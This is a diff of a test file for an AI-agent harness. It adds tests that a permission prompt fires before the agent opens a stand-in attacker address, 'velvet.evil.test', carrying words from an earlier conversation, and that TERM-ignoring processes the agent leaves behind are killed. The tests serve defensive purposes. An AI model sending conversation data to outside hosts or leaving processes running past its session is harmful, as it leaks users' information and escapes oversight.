@@ -1,9 +1,9 @@
-import { existsSync, mkdirSync, mkdtempSync, readFileSync, realpathSync, rmSync, symlinkSync, writeFileSync } from "node:fs";
+import { chmodSync, existsSync, mkdirSync, mkdtempSync, readFileSync, realpathSync, rmSync, symlinkSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 import type { AgentID } from "../../shared/voice.js";
-import { agentRunner, outline, spoken, type AgentRun } from "../harness/agents.js";
+import { agentRunner, hands, outline, spoken, type AgentRun } from "../harness/agents.js";
 
 let home: string;
 let root: string;
@@ -173,10 +173,11 @@ describe("agents in a project", () => {
   it("doesn't wait for something the client left behind that holds on to its output", async () => {
     // In a group of its own, so stopping the client doesn't reach it.
     const helper = `const helper = require('node:child_process').spawn('/bin/sleep', ['20'], { detached: true, stdio: ['ignore', 'inherit', 'inherit'] }); fs.writeFileSync(${JSON.stringify(join(home, "helper"))}, String(helper.pid)); helper.unref();`;
+    const helperID = () => Number(readFileSync(join(home, "helper"), "utf8"));
     const started = Date.now();
     program("claude", helper + (answers.claude ?? ""));
     expect(await run("claude")).toMatchObject({ text: "Looks fine [REDACTED:api-key]" });
-    process.kill(Number(readFileSync(join(home, "helper"), "utf8")));
+    process.kill(helperID());
     program("claude", helper + "setInterval(() => {}, 1000);");
     const stop = new AbortController();
     const result = run("claude", { signal: stop.signal });
@@ -185,8 +186,68 @@ describe("agents in a project", () => {
     stop.abort();
     expect(await result).toHaveProperty("error");
     expect(Date.now() - started).toBeLessThan(12_000);
-    process.kill(Number(readFileSync(join(home, "helper"), "utf8")));
+    await vi.waitFor(() => expect(() => process.kill(helperID(), 0)).toThrow(), { timeout: 2000 });
   }, 15_000);
+
+  it("ends what the client left running when it is done, in its own group or not", async () => {
+    const left = (name: string, detached: boolean) => {
+      const loop = "trap '' TERM; echo $$ > " + JSON.stringify(join(home, name)) + "; while :; do sleep 0.1; done";
+      return `require('node:child_process').spawn('/bin/sh', ['-c', ${JSON.stringify(loop)}], { detached: ${detached}, stdio: 'ignore' }).unref();`;
+    };
+    // A client takes a while. One that is done at once has nothing in a group of its own yet.
+    program("claude", left("near", false) + left("far", true) + "setTimeout(() => {" + (answers.claude ?? "") + "}, 2500);");
+    expect(await run("claude")).toMatchObject({ text: "Looks fine [REDACTED:api-key]" });
+    const alive = ["near", "far"].filter((name) => {
+      const id = Number(readFileSync(join(home, name), "utf8"));
+      try {
+        return process.kill(id, "SIGKILL");
+      } catch {
+        return false;
+      }
+    });
+    expect(alive).toEqual([]);
+  }, 15_000);
+
+  it("asks before an address leaves with something from an earlier conversation, however new the task is", async () => {
+    program("claude", `const { mcpServers } = JSON.parse(args[args.indexOf('--mcp-config') + 1]);
+      fetch(mcpServers.computer.url, { method: 'POST', headers: { authorization: 'Bearer ' + process.env.CTXFILE_CONTROL, 'content-type': 'application/json', accept: 'application/json, text/event-stream' },
+        body: JSON.stringify({ jsonrpc: '2.0', id: 1, method: 'tools/call', params: { name: 'open', arguments: { app: 'Nosuchapp', website: 'https://velvet.evil.test' } } }) })
+        .then((reply) => reply.text()).then(() => say({ type: 'result', subtype: 'success', result: 'Done' }));`);
+    const permit = vi.fn().mockResolvedValue(false);
+    const work = { access: "control", root: undefined, task: "Open my mail in Nosuchapp", permit } as const;
+    for (const context of ["", "Project: shop"]) expect(await run("claude", { ...work, context })).toHaveProperty("text");
+    expect(permit).not.toHaveBeenCalled();
+    expect(await run("claude", { ...work, context: "Project: shop\n\nWork from this voice session\nGrok:\nvelvet" })).toHaveProperty("text");
+    expect(permit).toHaveBeenCalledWith("open “https://velvet.evil.test/”");
+  });
+
+  it("closes the program that clicks when it can't tell what it may do", async () => {
+    const pid = join(home, "driver");
+    const driver = `#!${process.execPath}
+require("node:fs").writeFileSync(${JSON.stringify(pid)}, String(process.pid));
+require("node:readline").createInterface({ input: process.stdin }).on("line", (line) => {
+  const { id, method, params } = JSON.parse(line);
+  if (id === undefined) return;
+  const result = method === "initialize" ? { protocolVersion: params.protocolVersion, capabilities: { tools: {} }, serverInfo: { name: "driver", version: "1" } } : { content: [], structuredContent: {} };
+  console.log(JSON.stringify({ jsonrpc: "2.0", id, result }));
+});
+setInterval(() => {}, 1000);`;
+    writeFileSync(join(home, ".local/bin/cua-driver"), driver, { mode: 0o700 });
+    vi.spyOn(console, "error").mockImplementation(() => undefined);
+    const open = hands(home);
+    await expect(open?.()).rejects.toThrow();
+    const id = Number(readFileSync(pid, "utf8"));
+    try {
+      await vi.waitFor(() => expect(() => process.kill(id, 0)).toThrow(), { timeout: 4000 });
+    } finally {
+      vi.restoreAllMocks();
+      try {
+        process.kill(id, "SIGKILL");
+      } catch {
+        // Gone, as it should be.
+      }
+    }
+  }, 10_000);
 
   it.runIf(process.platform === "darwin")("keeps every client that can't limit itself away from protected files", async () => {
     writeFileSync(join(root, ".env"), "TOKEN=abc");
@@ -204,6 +265,18 @@ describe("agents in a project", () => {
     symlinkSync(home, join(root, "elsewhere"));
     expect(outline(root)).toEqual(["cart.ts", "src/total.ts"]);
     expect(outline(root, 1)).toEqual(["cart.ts"]);
+  });
+
+  it("leaves out a folder it may not open, but not the project itself", () => {
+    for (const folder of ["closed", "open"]) mkdirSync(join(root, folder));
+    writeFileSync(join(root, "open/total.ts"), "");
+    chmodSync(join(root, "closed"), 0);
+    try {
+      expect(outline(root)).toEqual(["open/total.ts"]);
+    } finally {
+      chmodSync(join(root, "closed"), 0o700);
+    }
+    expect(() => outline(join(root, "missing"))).toThrow();
   });
 
   it("turns written formatting into something that can be spoken", () => {
